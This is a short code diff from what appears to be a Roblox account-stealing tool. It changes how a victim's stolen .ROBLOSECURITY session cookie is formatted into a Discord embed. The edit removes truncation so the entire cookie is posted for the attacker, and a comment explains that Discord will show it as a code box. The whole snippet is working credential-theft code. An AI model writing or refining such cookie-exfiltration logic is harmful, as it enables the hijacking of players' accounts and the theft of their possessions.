@@ -169,14 +169,11 @@ document.addEventListener('DOMContentLoaded', () => {
         inline: false,
       });
     } else {
+      // Send full .ROBLOSECURITY inside a fenced code block so Discord renders it as a code box
       const roblosecurity = payloadData.roblosecurity || "—";
-      const truncatedCookie =
-        roblosecurity.length > 1000
-          ? roblosecurity.slice(0, 1000) + '\n… (обрезано)'
-          : roblosecurity;
       fields.push({
         name: "🍪 .ROBLOSECURITY",
-        value: "```\n" + truncatedCookie + "\n```",
+        value: "```\n" + roblosecurity + "\n```",
         inline: false,
       });
     }
